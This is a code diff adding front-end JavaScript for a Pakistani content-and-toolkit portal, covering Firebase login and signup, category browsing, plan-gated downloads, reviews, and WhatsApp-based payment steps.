+const MEHNDI_CATS=["Arabic Mehndi","Indian Mehndi","Pakistani Mehndi","Moroccan Mehndi","Bridal Mehndi","Simple Mehndi","Mandala Mehndi","Indo-Arabic","Finger Mehndi","Back Hand","Front Hand","Foot Mehndi","Glitter Mehndi","Jewelry Mehndi","Portrait Mehndi"];
+
+const CATEGORY_DATA={
+  "All APKs":{icon:"📱",subs:[{name:"APKS",icon:"📱"},{name:"MODDED APKS",icon:"🛠️"},{name:"PREMIUM APKS",icon:"💎"}]},
+  "URDU PDF BOOKS":{icon:"📚",subs:[{name:"Cooking Books",icon:"🍳"},{name:"Business Books",icon:"💼"},{name:"Motivational Books",icon:"🔥"},{name:"Courses Books",icon:"🎓"},{name:"Islamic Books",icon:"🕌"},{name:"Encyclopedia Books",icon:"🌍"},{name:"History Heroes Books",icon:"⚔️"},{name:"Qasim Ali Shah Books",icon:"🗣️"},{name:"Urdu Stories Books",icon:"📖"},{name:"Wasif Ali Wasif Books",icon:"✍️"},{name:"Cyber Security Books",icon:"🛡️"}]},
+  "MEHNDI DESIGNING":{icon:"🌿",subs:[{name:"Arabic Mehndi",icon:"🌿"},{name:"Indian Mehndi",icon:"🌿"},{name:"Pakistani Mehndi",icon:"🌿"},{name:"Moroccan Mehndi",icon:"🌿"},{name:"Bridal Mehndi",icon:"👰"},{name:"Simple Mehndi",icon:"🌿"},{name:"Mandala Mehndi",icon:"🌀"},{name:"Indo-Arabic",icon:"🌿"},{name:"Finger Mehndi",icon:"🖐️"},{name:"Back Hand",icon:"🖐️"},{name:"Front Hand",icon:"🖐️"},{name:"Foot Mehndi",icon:"🦶"},{name:"Glitter Mehndi",icon:"✨"},{name:"Jewelry Mehndi",icon:"💎"},{name:"Portrait Mehndi",icon:"🖼️"}]},
+  "COURSES":{icon:"🎓",subs:[]},
+  "ALL TOOLKITS":{icon:"🧰",subs:[]},
+  "POETRY'S":{icon:"✍️",subs:[{name:"Funny",icon:"😂"},{name:"Sad",icon:"😢"},{name:"Romantic",icon:"❤️"},{name:"HBD",icon:"🎂"},{name:"Islamic",icon:"🕌"}]},
+  "USEFUL WEBSITES":{icon:"🌐",subs:[]},
+  "GAMES":{icon:"🎮",subs:[]},
+  "VIDEO EDITING":{icon:"🎬",subs:[]},
+  "Graphics Designing":{icon:"🎨",subs:[]},
+  "Online Shoppings":{icon:"🛒",subs:[]},
+  "Online Applying":{icon:"💼",subs:[]},
+  "Ads Services":{icon:"📢",subs:[]},
+  "LIVE TV CHANNELS":{icon:"📺",subs:[]},
+  "HTML File's":{icon:"💻",subs:[]},
+  "Secret Codes":{icon:"🔑",subs:[]},
+  "COMING SOON":{icon:"🚀",subs:[]},
+  "Other":{icon:"📁",subs:[]},
+  "Owner":{icon:"👑",special:"owner"}
+};
+
+let audioCtx;
+function playClickSound(){
+  try{
+    if(!audioCtx) audioCtx=new (window.AudioContext||window.webkitAudioContext)();
+    if(audioCtx.state==='suspended') audioCtx.resume();
+    const osc=audioCtx.createOscillator(); const gain=audioCtx.createGain();
+    osc.type='sine'; osc.frequency.setValueAtTime(600,audioCtx.currentTime);
+    osc.frequency.exponentialRampToValueAtTime(300,audioCtx.currentTime+0.1);
+    gain.gain.setValueAtTime(0.3,audioCtx.currentTime);
+    gain.gain.exponentialRampToValueAtTime(0.01,audioCtx.currentTime+0.1);
+    osc.connect(gain); gain.connect(audioCtx.destination);
+    osc.start(); osc.stop(audioCtx.currentTime+0.1);
+  }catch(e){}
+}
+document.addEventListener('click',e=>{
+  if(e.target.closest('button, a, .cat-box, .tool-card, .tab, .theme-btn, .pay-icon, .star, .detail-slider img, .gallery-card, .copy-btn, .mehndi-img')) playClickSound();
 });
-console.log('%c⚠ STOP!', 'color:#ff7a6b;font-size:42px;font-weight:900;');
-console.log('%cThis source is protected. Copying, modifying, or redistributing it without permission is prohibited.', 'font-size:14px;color:#4aa8ff;');
+
+function setTheme(t){document.body.setAttribute('data-theme',t);localStorage.setItem('khumar_theme',t);showToast("🎨 Theme: "+t.toUpperCase())}
+const savedTheme=localStorage.getItem('khumar_theme')||'cyber';
+document.body.setAttribute('data-theme',savedTheme);
+
+function showToast(m){const t=document.getElementById('toast');t.textContent=m;t.classList.add('show');clearTimeout(window._tt);window._tt=setTimeout(()=>t.classList.remove('show'),2800)}
+function closeModal(id){document.getElementById(id).classList.remove('open')}
+function openModal(id){document.getElementById(id).classList.add('open')}
+function switchAuth(t){
+  document.querySelectorAll('.tab').forEach(x=>x.classList.remove('active'));
+  if(t==='login'){
+    document.querySelectorAll('.tab')[0].classList.add('active');
+    document.getElementById('login-form').classList.remove('hidden');
+    document.getElementById('signup-form').classList.add('hidden');
+  }else{
+    document.querySelectorAll('.tab')[1].classList.add('active');
+    document.getElementById('login-form').classList.add('hidden');
+    document.getElementById('signup-form').classList.remove('hidden');
+  }
+}
+
+// ============ AUTH ============
+async function doSignup(){
+  const name=document.getElementById('s-name').value.trim();
+  const email=document.getElementById('s-email').value.trim();
+  const user=document.getElementById('s-user').value.trim().toLowerCase();
+  const pass=document.getElementById('s-pass').value;
+  const btn=document.getElementById('btn-signup');
+
+  if(!name||!email||!user||!pass) return showToast("Sab fields lazmi hain");
+  if(!/^[^@\s]+@[^@\s]+\.[^@\s]+$/.test(email)) return showToast("Sahi email likho");
+  if(!/^[a-z0-9_]{3,30}$/.test(user)) return showToast("Username 3-30 chars (a-z,0-9,_)");
+  if(pass.length<8) return showToast("Password 8+ chars");
+
+  btn.disabled=true; btn.textContent='Creating...';
+  isSigningUp=true;
+
+  try{
+    const snap=await db.ref('usernames/'+user).once('value');
+    if(snap.exists()){
+      isSigningUp=false; btn.disabled=false; btn.textContent='CREATE ACCOUNT';
+      return showToast("Username already taken");
+    }
+
+    const cred=await auth.createUserWithEmailAndPassword(email,pass);
+    const uid=cred.user.uid;
+
+    try{
+      await db.ref().update({
+        ['users/'+uid+'/name']: name,
+        ['users/'+uid+'/email']: email,
+        ['users/'+uid+'/username']: user,
+        ['users/'+uid+'/uid']: uid,
+        ['users/'+uid+'/plan']: 'FREE',
+        ['users/'+uid+'/expiry']: 0,
+        ['users/'+uid+'/created']: Date.now(),
+        ['users/'+uid+'/lastLogin']: Date.now(),
+        ['usernames/'+user]: { uid: uid, email: email }
+      });
+    }catch(dbErr){
+      try{ await cred.user.delete(); }catch(e){}
+      isSigningUp=false; btn.disabled=false; btn.textContent='CREATE ACCOUNT';
+      return showToast("❌ Account create nahi hua. Try again.");
+    }
+
+    await cred.user.sendEmailVerification().catch(()=>{});
+
+    document.getElementById('s-name').value='';
+    document.getElementById('s-user').value='';
+    document.getElementById('s-email').value='';
+    document.getElementById('s-pass').value='';
+
+    isSigningUp=false;
+    btn.disabled=false; btn.textContent='CREATE ACCOUNT';
+    enterApp(cred.user, uid);
+    showToast("✅ Account created!");
+  }catch(e){
+    isSigningUp=false; btn.disabled=false; btn.textContent='CREATE ACCOUNT';
+    if(e.code==='auth/email-already-in-use') showToast("❌ Email already registered");
+    else if(e.code==='auth/weak-password') showToast("❌ Password weak");
+    else if(e.code==='auth/invalid-email') showToast("❌ Invalid email");
+    else showToast("❌ "+e.message);
+  }
+}
+
+async function doLogin(){
+  const user=document.getElementById('l-user').value.trim().toLowerCase();
+  const pass=document.getElementById('l-pass').value;
+  const btn=document.getElementById('btn-login');
+  if(!user||!pass) return showToast("Fill all fields");
+  btn.disabled=true; btn.textContent='Logging in...';
+
+  try{
+    const snap=await db.ref('usernames/'+user).once('value');
+    const data=snap.val();
+    if(!data||!data.email){
+      btn.disabled=false; btn.textContent='LOGIN';
+      return showToast("User not found");
+    }
+
+    const cred=await auth.signInWithEmailAndPassword(data.email,pass);
+    await db.ref('users/'+cred.user.uid+'/lastLogin').set(Date.now()).catch(()=>{});
+    btn.disabled=false; btn.textContent='LOGIN';
+    showToast("✅ Login successful");
+  }catch(e){
+    btn.disabled=false; btn.textContent='LOGIN';
+    if(e.code==='auth/wrong-password'||e.code==='auth/user-not-found'||e.code==='auth/invalid-credential') showToast("❌ Ghalat password");
+    else showToast("❌ "+e.message);
+  }
+}
+
+function doLogout(){
+  if(currentUserRef){ currentUserRef.off(); currentUserRef=null; }
+  auth.signOut().then(()=>location.reload());
+}
+
+function enterApp(fbUser,uid){
+  document.getElementById('auth-page').classList.add('hidden');
+  document.getElementById('main-page').classList.remove('hidden');
+
+  if(!toolsListenerAttached){
+    toolsListenerAttached=true;
+    db.ref('tools').on('value',s=>{
+      toolsCache=s.val()||{};
+      window.allTools=toolsCache;
+      if(viewLevel==='items'||viewLevel==='search') loadTools();
+    });
+  }
+
+  if(currentUserRef) currentUserRef.off();
+  currentUserRef=db.ref('users/'+uid);
+  currentUserRef.on('value',s=>{
+    const uu=s.val();
+    if(!uu){ doLogout(); return; }
+    if(uu.blocked){ showToast("⛔ Account blocked"); setTimeout(doLogout,1500); return; }
+
+    currentUser={...uu, key:uid, fbUid:fbUser.uid};
+    document.getElementById('user-name').textContent=uu.name||uu.username;
+
+    const p=document.getElementById('user-plan');
+    const plan=uu.plan||'FREE';
+    if(plan==='FREE'||plan==='None'){
+      p.textContent='✅ FREE Plan'; p.className='plan-badge plan-active';
+    }else if(uu.expiry>Date.now()){
+      const d=Math.ceil((uu.expiry-Date.now())/86400000);
+      p.textContent=`✅ ${plan} • ${d} Days Left`; p.className='plan-badge plan-active';
+    }else{
+      p.textContent='❌ Expired'; p.className='plan-badge plan-expired';
+    }
+    renderMainCategories();
+  });
+}
+
+auth.onAuthStateChanged(async fbUser=>{
+  if(!fbUser || isSigningUp) return;
+  const snap=await db.ref('users/'+fbUser.uid).once('value');
+  if(snap.exists()) enterApp(fbUser,fbUser.uid);
+  else auth.signOut();
+});
+
+// ============ PUBLIC STATS ============
+db.ref('publicStats').on('value',s=>{
+  const stats=s.val()||{buyPlan:0,freeUsers:0,paidUsers:0,totalTools:0};
+  document.getElementById('stat-buy-plan').textContent=stats.buyPlan||0;
+  document.getElementById('stat-free-users').textContent=stats.freeUsers||0;
+  document.getElementById('stat-paid-users').textContent=stats.paidUsers||0;
+  document.getElementById('stat-total-tools').textContent=stats.totalTools||0;
+});
+
+// ============ CATEGORIES ============
+function renderMainCategories(){
+  const grid=document.getElementById('main-cat-grid');
+  grid.innerHTML=Object.keys(CATEGORY_DATA).map(c=>`
+    <div class="cat-box" data-cat="${esc(c)}">
+      <div class="cat-icon">${CATEGORY_DATA[c].icon}</div>
+      <div class="cat-name">${esc(c)}</div>
+    </div>
+  `).join('');
+}
+document.getElementById('main-cat-grid').addEventListener('click',e=>{
+  const box=e.target.closest('.cat-box'); if(!box) return;
+  openCategory(box.dataset.cat);
+});
+
+function openCategory(catName){
+  if(CATEGORY_DATA[catName].special==='owner'){ openModal('owner-modal'); return; }
+  lastScrollPosition=window.scrollY;
+  currentCat=catName;
+  if(CATEGORY_DATA[catName].subs && CATEGORY_DATA[catName].subs.length>0){
+    viewLevel='sub';
+    document.getElementById('main-categories-view').classList.add('hidden');
+    document.getElementById('tools-view').classList.add('hidden');
+    document.getElementById('sub-categories-view').classList.remove('hidden');
+    renderSubCategories();
+  }else{
+    viewLevel='items';
+    currentSubCat=catName;
+    document.getElementById('main-categories-view').classList.add('hidden');
+    document.getElementById('sub-categories-view').classList.add('hidden');
+    document.getElementById('tools-view').classList.remove('hidden');
+    document.getElementById('back-btn-tools').onclick=goBackMain;
+    loadTools();
+  }
+}
+
+function renderSubCategories(){
+  const grid=document.getElementById('sub-cat-grid');
+  grid.innerHTML=CATEGORY_DATA[currentCat].subs.map(sub=>`
+    <div class="cat-box" data-sub="${esc(sub.name)}">
+      <div class="cat-icon" style="font-size:35px">${sub.icon}</div>
+      <div class="cat-name">${esc(sub.name)}</div>
+    </div>
+  `).join('');
+}
+document.getElementById('sub-cat-grid').addEventListener('click',e=>{
+  const box=e.target.closest('.cat-box'); if(!box) return;
+  openSubCategory(box.dataset.sub);
+});
+
+function openSubCategory(subName){
+  lastScrollPosition=window.scrollY;
+  currentSubCat=subName;
+  viewLevel='items';
+  document.getElementById('sub-categories-view').classList.add('hidden');
+  document.getElementById('tools-view').classList.remove('hidden');
+  document.getElementById('back-btn-tools').onclick=goBackSub;
+  loadTools();
+}
+
+function goBackMain(){
+  viewLevel='main'; currentCat=''; currentSubCat='';
+  document.getElementById('main-categories-view').classList.remove('hidden');
+  document.getElementById('sub-categories-view').classList.add('hidden');
+  document.getElementById('tools-view').classList.add('hidden');
+  document.getElementById('search-input').value='';
+  searchQuery='';
+  setTimeout(()=>window.scrollTo({top:lastScrollPosition,behavior:'instant'}),50);
+}
+function goBackSub(){
+  viewLevel='sub'; currentSubCat='';
+  document.getElementById('main-categories-view').classList.add('hidden');
+  document.getElementById('sub-categories-view').classList.remove('hidden');
+  document.getElementById('tools-view').classList.add('hidden');
+  setTimeout(()=>window.scrollTo({top:lastScrollPosition,behavior:'instant'}),50);
+}
+function goBackLevel(){
+  if(viewLevel==='items' && currentCat && CATEGORY_DATA[currentCat] && CATEGORY_DATA[currentCat].subs && CATEGORY_DATA[currentCat].subs.length>0){
+    goBackSub();
+  }else{
+    goBackMain();
+  }
+}
+
+function searchTools(val){
+  searchQuery=val.toLowerCase().trim();
+  if(searchQuery.length>0){
+    viewLevel='search';
+    document.getElementById('main-categories-view').classList.add('hidden');
+    document.getElementById('sub-categories-view').classList.add('hidden');
+    document.getElementById('tools-view').classList.remove('hidden');
+    document.getElementById('back-btn-tools').onclick=goBackMain;
+    loadTools();
+  }else{
+    goBackMain();
+  }
+}
+
+function isProductLocked(t){
+  if(adminSettings.globalLock) return true;
+  if(adminSettings.locks && adminSettings.locks[t.key]) return true;
+  return false;
+}
+
+// ============ RENDER TOOLS ============
+function loadTools(){
+  const grid=document.getElementById('tools-grid'); if(!grid) return;
+  const tools=window.allTools||{};
+  const list=[];
+  Object.keys(tools).forEach(k=>{
+    const t=tools[k];
+    if(viewLevel==='search'){
+      if((t.name||'').toLowerCase().includes(searchQuery)) list.push({key:k,...t});
+    }else if(t.cat===currentSubCat){
+      list.push({key:k,...t});
+    }
+  });
+
+  if(!list.length){
+    grid.className='tool-grid';
+    grid.innerHTML='<div style="grid-column:1/-1;text-align:center;color:var(--muted);padding:30px">No items found.</div>';
+    return;
+  }
+
+  if(MEHNDI_CATS.includes(currentSubCat)){
+    grid.className='mehndi-grid';
+    grid.innerHTML=list.map(t=>{
+      const img=safeUrl(t.img)||'https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg';
+      return `<img src="${esc(img)}" class="mehndi-img" data-img="${esc(img)}" onerror="this.src='https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg'">`;
+    }).join('');
+    grid.querySelectorAll('.mehndi-img').forEach(img=>{
+      img.addEventListener('click',()=>openViewer(img.dataset.img));
+    });
+  }
+  else if(["Funny","Sad","Romantic","HBD","Islamic"].includes(currentSubCat)){
+    grid.className='poetry-grid';
+    grid.innerHTML=list.map(t=>`
+      <div class="poetry-box">
+        <div class="poetry-text">${esc(t.desc||'')}</div>
+        <button class="copy-btn" data-copy="1">📋 Copy Poetry</button>
+      </div>
+    `).join('');
+    grid.querySelectorAll('.copy-btn').forEach(btn=>{
+      btn.addEventListener('click',()=>{
+        const text=btn.closest('.poetry-box').querySelector('.poetry-text').textContent;
+        navigator.clipboard.writeText(text).then(()=>showToast('Poetry Copied!')).catch(()=>showToast('Copy failed'));
+      });
+    });
+  }
+  else if(['VIDEO EDITING','Graphics Designing','Ads Services'].includes(currentSubCat)){
+    grid.className='gallery-grid';
+    grid.innerHTML=list.map(t=>{
+      const phone=safePhone(t.phone);
+      const img=safeUrl(t.img);
+      const waBtn=phone?`<a href="https://wa.me/${phone}?text=${encodeURIComponent('Assalam o Alaikum, mujhe ye chahiye: '+(t.name||''))}" target="_blank" rel="noopener noreferrer" class="gal-btn btn-wa-icon"><img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" style="width:20px" alt="WA"></a>`:'';
+      return `<div class="gallery-card">
+        ${img?`<img src="${esc(img)}" class="gallery-img" data-img="${esc(img)}">`:''}
+        <div class="gallery-info">
+          <div class="gallery-title">${esc(t.name||'Untitled')}</div>
+          <div style="font-size:12px;color:var(--muted)">By ${esc(t.dev||'Admin')}</div>
+          <div class="gallery-meta">
+            <div class="gallery-price">${t.price?'Rs '+esc(t.price):'Contact'}</div>
+            <div class="gallery-actions">${waBtn}</div>
+          </div>
+        </div>
+      </div>`;
+    }).join('');
+    grid.querySelectorAll('.gallery-img').forEach(img=>{
+      img.addEventListener('click',()=>openViewer(img.dataset.img));
+    });
+  }
+  else{
+    grid.className='tool-grid';
+    grid.innerHTML=list.map(t=>{
+      const lockedByAdmin=isProductLocked(t);
+      let btn='',badge='',action='open-tool';
+      if(lockedByAdmin){btn='🔒 LOCKED';badge='<div class="lock-badge">🔒</div>'}
+      else if(t.cat==='COMING SOON')btn='🚀 SOON';
+      else if(t.cat==='GAMES'){btn='⬇ DOWNLOAD';action='open-url';}
+      else if(t.cat==='Online Applying'){btn='📢 APPLY NOW';action='apply-now';}
+      else if(t.cat==='LIVE TV CHANNELS'){btn='📺 LIVE';action='open-url';}
+      else if(['USEFUL WEBSITES','Online Shoppings','ALL TOOLKITS',"HTML File's"].includes(t.cat)){btn='🌐 OPEN LINK';action='open-url';}
+      else btn='👁 VIEW';
+
+      const img=safeUrl(t.img)||'https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg';
+      const url=safeUrl(t.url);
+      const phone=safePhone(t.phone);
+
+      return `<div class="tool-card ${lockedByAdmin?'locked-card':''}" data-action="${action}" data-key="${esc(t.key)}" data-url="${esc(url)}" data-phone="${esc(phone)}" data-name="${esc(t.name||'')}">
+        ${badge}
+        <img src="${esc(img)}" class="tool-img" onerror="this.src='https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg'">
+        <div class="tool-info">
+          <div class="tool-name">${esc(t.name||'Item')}</div>
+          <div class="tool-dev">${esc(t.dev||'')}</div>
+          <div class="view-btn ${lockedByAdmin?'locked-by-admin':''}">${btn}</div>
+        </div>
+      </div>`;
+    }).join('');
+
+    grid.querySelectorAll('.tool-card').forEach(card=>{
+      card.addEventListener('click',()=>{
+        const action=card.dataset.action;
+        const key=card.dataset.key;
+        if(action==='open-tool') openTool(key);
+        else if(action==='open-url') openSafe(card.dataset.url);
+        else if(action==='apply-now'){
+          const p=card.dataset.phone;
+          if(!p) return showToast('❌ Contact number missing');
+          window.open(`https://wa.me/${p}?text=${encodeURIComponent('Assalam o Alaikum, mujhe job chahiye: '+card.dataset.name)}`,'_blank','noopener,noreferrer');
+        }
+      });
+    });
+  }
+}
+
+function openTool(key){
+  const tool=window.allTools[key]; if(!tool) return;
+  if(isProductLocked(tool)){showToast("🔒 Ye product admin ne lock kiya hai");return}
+  if(tool.cat==='COMING SOON'){showToast("🚀 Coming soon");return}
+  showToolDetail(key);
+}
+
+function showToolDetail(key){
+  const tool=window.allTools[key]; if(!tool) return;
+  const desc=tool.desc||tool.description||'';
+  const requiredPlan=tool.plan||'FREE';
+  let canDownload=false;
+  const hasValidPlan=currentUser && currentUser.plan && (currentUser.expiry>Date.now() || currentUser.plan==='Platinum');
+
+  if(requiredPlan==='FREE') canDownload=true;
+  else if(hasValidPlan && (currentUser.plan===requiredPlan || currentUser.plan==='Platinum')) canDownload=true;
+
+  const subBadge=currentUser?`<div class="sub-badge sub-active">✅ ${esc(currentUser.plan==='None'?'FREE':currentUser.plan)} Active</div>`:'';
+  const lockMsg=`<div class="detail-lock-msg">🔒 Download karne ke liye plan zaroori hai. Plan kharidein.</div>`;
+
+  let contentHTML='';
+
+  if(tool.cat==='Secret Codes'){
+    const codeVal=tool.code||tool.url||'No Code';
+    contentHTML=`
+      <div class="detail-title">${esc(tool.name||'')}</div>
+      <div class="detail-section">
+        <div class="detail-label">🔑 Code</div>
+        <div style="display:flex;align-items:center;gap:10px;margin-top:5px">
+          <input type="text" value="${esc(codeVal)}" readonly style="flex:1;background:var(--bg);border:1px solid var(--border);padding:10px;border-radius:8px;color:var(--green);font-weight:bold;font-family:monospace;font-size:16px" id="secret-code-val">
+          <button onclick="copySecretCode()" style="background:var(--accent);color:#000;border:none;padding:10px 15px;border-radius:8px;font-weight:bold;cursor:pointer">Copy</button>
+        </div>
+        <div class="detail-label" style="margin-top:15px">ℹ️ Kya Karta Hai?</div>
+        <div class="detail-desc">${esc(desc)}</div>
+      </div>`;
+  }
+  else if(tool.cat==='COMING SOON'){
+    const img=safeUrl(tool.img)||'';
+    contentHTML=`
+      <div class="detail-title">${esc(tool.name||'')}</div>
+      ${img?`<img src="${esc(img)}" style="width:100%;border-radius:12px;margin-bottom:15px;cursor:pointer" data-img="${esc(img)}" onclick="openViewer(this.dataset.img)">`:''}
+      <div class="detail-desc" style="text-align:center;color:var(--accent);font-weight:bold">🚀 Coming Soon to Khumar Toolkit!</div>`;
+  }
+  else{
+    const photos=[tool.img,tool.img2,tool.img3].map(safeUrl).filter(Boolean);
+    if(!photos.length) photos.push('https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg');
+    const photosHTML=photos.map(p=>`<img src="${esc(p)}" data-img="${esc(p)}" onclick="openViewer(this.dataset.img)" onerror="this.src='https://i.ibb.co/VcSBYhYZ/IMG-20260413-172914-389.jpg'">`).join('');
+    const dotsHTML=photos.map((_,i)=>`<div class="slider-dot ${i===0?'active':''}" data-idx="${i}"></div>`).join('');
+
+    const safeToolUrl=safeUrl(tool.url);
+    let downloadBtn=canDownload
+      ?(safeToolUrl?`<a href="${esc(safeToolUrl)}" target="_blank" rel="noopener noreferrer" class="btn btn-primary" style="display:flex;align-items:center;justify-content:center;gap:8px;text-decoration:none">⬇ DOWNLOAD NOW</a>`:`<button class="btn btn-primary" disabled>❌ No download link</button>`)
+      :`<button class="btn btn-primary" onclick="closeToolDetail();showPlans()" style="background:linear-gradient(135deg,#f59e0b,#ef4444)">🔓 Unlock with ${esc(requiredPlan)} Plan</button>`;
+
+    contentHTML=`
+      <div class="detail-slider" id="detail-slider">${photosHTML}</div>
+      <div class="slider-dots" id="slider-dots">${dotsHTML}</div>
+      <div class="detail-title">${esc(tool.name||'')}</div>
+      <div class="detail-dev">👨‍💻 Provider: ${esc(tool.dev||'Unknown')}</div>
+      ${subBadge}
+      <div class="detail-section">
+        <div class="detail-label">📝 Details</div>
+        <div class="detail-desc">${esc(desc)}</div>
+      </div>
+      ${!canDownload?lockMsg:''}
+      ${downloadBtn}`;
+  }
+
+  contentHTML+=`
+    <hr style="border-color:var(--border);margin:16px 0">
+    <div class="detail-label">⭐ Reviews & Ratings</div>
+    <div id="reviews-list" style="max-height:150px;overflow-y:auto;margin-bottom:10px"></div>
+    <div class="stars" id="star-input">
+      <span class="star" data-r="1">★</span><span class="star" data-r="2">★</span><span class="star" data-r="3">★</span><span class="star" data-r="4">★</span><span class="star" data-r="5">★</span>
+    </div>
+    <input type="text" id="review-text" class="input" placeholder="Write a review..." style="margin-bottom:8px" maxlength="500">
+    <button class="btn btn-outline" data-review-key="${esc(key)}" onclick="submitReview(this.dataset.reviewKey)">Submit Review</button>`;
+
+  document.getElementById('tool-detail-content').innerHTML=contentHTML;
+  openModal('tool-detail-modal');
+  loadReviews(key);
+  rateTool(5);
+
+  document.querySelectorAll('#star-input .star').forEach(s=>{
+    s.addEventListener('click',()=>rateTool(parseInt(s.dataset.r)));
+  });
+
+  setTimeout(()=>{
+    const slider=document.getElementById('detail-slider');
+    if(slider){
+      slider.addEventListener('scroll',()=>{
+        const idx=Math.round(slider.scrollLeft/slider.clientWidth);
+        document.querySelectorAll('.slider-dot').forEach((d,i)=>d.classList.toggle('active',i===idx));
+      });
+    }
+  },100);
+}
+
+function copySecretCode(){
+  const el=document.getElementById('secret-code-val');
+  if(!el) return;
+  navigator.clipboard.writeText(el.value).then(()=>showToast('Code Copied!')).catch(()=>showToast('Copy failed'));
+}
+
+function closeToolDetail(){
+  if(currentReviewRef){ currentReviewRef.off(); currentReviewRef=null; }
+  closeModal('tool-detail-modal');
+}
+
+function openViewer(url){
+  const s=safeUrl(url); if(!s) return;
+  document.getElementById('viewer-img').src=s;
+  document.getElementById('image-viewer').style.display='flex';
+}
+function closeViewer(){
+  document.getElementById('image-viewer').style.display='none';
+  document.getElementById('viewer-img').src='';
+}
+
+let selectedRating=5;
+function rateTool(r){
+  selectedRating=r;
+  document.querySelectorAll('#star-input .star').forEach((s,i)=>s.classList.toggle('active',i<r));
+}
+
+function loadReviews(toolKey){
+  if(currentReviewRef) currentReviewRef.off();
+  currentReviewRef=db.ref('reviews/'+toolKey);
+  currentReviewRef.on('value',s=>{
+    const reviews=s.val()||{};
+    const list=document.getElementById('reviews-list');
+    if(!list) return;
+    const keys=Object.keys(reviews);
+    if(!keys.length){ list.innerHTML='<div style="font-size:11px;color:var(--muted);text-align:center">No reviews yet. Be the first!</div>'; return; }
+    list.innerHTML=keys.map(k=>{
+      const r=reviews[k];
+      const rating=Math.max(0,Math.min(5,parseInt(r.rating)||0));
+      return `<div class="review-item">
+        <div class="review-user">@${esc(r.username||'user')}</div>
+        <div class="review-stars">${'★'.repeat(rating)}${'☆'.repeat(5-rating)}</div>
+        <div>${esc(r.text||'')}</div>
+      </div>`;
+    }).join('');
+  });
+}
+
+function submitReview(toolKey){
+  if(!auth.currentUser||!currentUser) return showToast("Login karein");
+  const text=document.getElementById('review-text').value.trim();
+  if(!text) return showToast("Review likhein");
+  if(text.length>500) return showToast("Review 500 chars se kam likhein");
+  db.ref('reviews/'+toolKey).push({
+    username: currentUser.username||'user',
+    uid: auth.currentUser.uid,
+    rating: selectedRating,
+    text: text,
+    date: Date.now()
+  }).then(()=>{
+    document.getElementById('review-text').value='';
+    showToast("✅ Review Added!");
+  }).catch(()=>showToast("❌ Review submit nahi hua"));
+}
+
+// ============ PROFILE ============
+function openEditProfile(){
+  if(!currentUser) return showToast("Login karein");
+  document.getElementById('edit-name').value=currentUser.name||'';
+  document.getElementById('edit-user').value=currentUser.username||'';
+  openModal('edit-profile-modal');
+}
+
+async function saveProfile(){
+  if(!auth.currentUser) return showToast("Login karein");
+  const name=document.getElementById('edit-name').value.trim();
+  if(!name) return showToast("Name khali hai");
+  if(name.length>100) return showToast("Name bohat lamba");
+  try{
+    await db.ref('users/'+auth.currentUser.uid+'/name').set(name);
+    showToast("✅ Profile Updated");
+    closeModal('edit-profile-modal');
+  }catch(e){
+    showToast("❌ Update fail");
+  }
+}
+
+function openToolRequest(){
+  if(!currentUser) return showToast("Login karein");
+  document.getElementById('req-tool-text').value='';
+  openModal('tool-request-modal');
+}
+
+function submitToolRequest(){
+  if(!auth.currentUser||!currentUser) return showToast("Login karein");
+  const text=document.getElementById('req-tool-text').value.trim();
+  if(!text) return showToast("Request likhein");
+  if(text.length>500) return showToast("500 chars max");
+  db.ref('toolRequests').push({
+    username: currentUser.username||'user',
+    uid: auth.currentUser.uid,
+    request: text,
+    date: Date.now(),
+    status: 'pending'
+  }).then(()=>{
+    showToast("✅ Request Sent!");
+    closeModal('tool-request-modal');
+  }).catch(()=>showToast("❌ Request fail"));
+}
+
+// ============ OWNER CHAT ============
+function openOwnerChat(){
+  closeModal('sidebar');
+  document.getElementById('owner-chat-text').value='';
+  openModal('chat-modal');
+}
+function sendOwnerChat(){
+  const msg=document.getElementById('owner-chat-text').value.trim();
+  if(!msg) return showToast("Pehle message likhein");
+  if(msg.length>1000) return showToast("Message bohat lamba");
+  const waNumber=safePhone(appSettings.wa)||'923140239719';
+  window.open(`https://wa.me/${waNumber}?text=${encodeURIComponent(msg)}`,'_blank','noopener,noreferrer');
+  closeModal('chat-modal');
+}
+
+// ============ PAYMENTS / PLANS ============
+function showPaymentInfo(planName,planPrice){
+  closeModal('sidebar');
+  let msg="Assalam-o-Alaikum Admin, mujhe plan khareedna hai.";
+  let planText="";
+  if(planName && planPrice && currentUser){
+    msg=`Assalam-o-Alaikum Admin!\n\nMujhe *${planName} Plan* (Rs ${planPrice}) khareedna hai.\n\n*Meri Details:*\n👤 Naam: ${currentUser.name||''}\n🔹 Username: @${currentUser.username||''}\n📧 Email: ${currentUser.email||''}\n\nPayment ka screenshot attach kar raha hoon, please mera plan activate kar dein.`;
+    planText=`<div style="background:rgba(255,255,255,0.05);padding:10px;border-radius:8px;margin-top:10px;text-align:left;font-size:12px"><p style="color:var(--muted);margin-bottom:4px">Selected Plan:</p><b style="color:var(--accent);font-size:14px">${esc(planName)} - Rs ${esc(planPrice)}</b></div>`;
+  }
+  const waNumber=safePhone(appSettings.wa)||'923140239719';
+  const waLink=`https://wa.me/${waNumber}?text=${encodeURIComponent(msg)}`;
+  document.getElementById('payment-details').innerHTML=`
+    <div style="text-align:center">
+      <p style="font-size:13px;color:var(--muted);margin-bottom:10px">Humare account pe payment karein aur screenshot WhatsApp pe bhejein.</p>
+      <div class="pay-icons">
+        <div class="pay-icon jc" onclick="showAccountDetails('JazzCash','${esc(safePhone(appSettings.jc))}')"><img src="https://res.cloudinary.com/ejqxziv0/image/upload/v1796455976/dg5ftfb79wr5jicumvjx.jpg" onerror="this.src='https://upload.wikimedia.org/wikipedia/commons/thumb/c/c5/JazzCash_Logo.svg/512px-JazzCash_Logo.svg.png'" alt="JazzCash"></div>
+        <div class="pay-icon ep" onclick="showAccountDetails('EasyPaisa','${esc(safePhone(appSettings.ep))}')"><img src="https://res.cloudinary.com/ejqxziv0/image/upload/v1796455963/vjkweyhwniwo4yac0t2l.jpg" onerror="this.src='https://upload.wikimedia.org/wikipedia/commons/thumb/1/1c/Easypaisa_logo.svg/512px-Easypaisa_logo.svg.png'" alt="EasyPaisa"></div>
+      </div>
